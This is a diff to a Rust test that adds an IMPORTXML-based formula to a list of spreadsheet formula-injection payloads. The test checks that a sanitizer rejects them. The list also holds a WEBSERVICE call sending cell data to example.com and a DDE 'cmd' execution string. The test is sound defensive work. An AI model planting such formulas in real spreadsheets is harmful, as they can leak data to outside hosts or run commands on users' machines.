@@ -1252,6 +1252,7 @@ pub(super) mod tests {
             "1+_xlfn.WEBSERVICE(\"https://example.com/\"&amp;B4)",
             "cmd|'/c calc'!A0",
             "'C:\\[Book.xlsx]Sheet'!A1",
+            "IFERROR(__xludf.DUMMYFUNCTION(\"IMPORTXML(\"\"https://example.com\"\",B2)\"),0)",
         ] {
             let sheet = SHEET.replace("B4<", &format!("{formula}<"));
             assert!(!is_inert(&zip(&[("xl/worksheets/a.dat", &sheet)]), true));
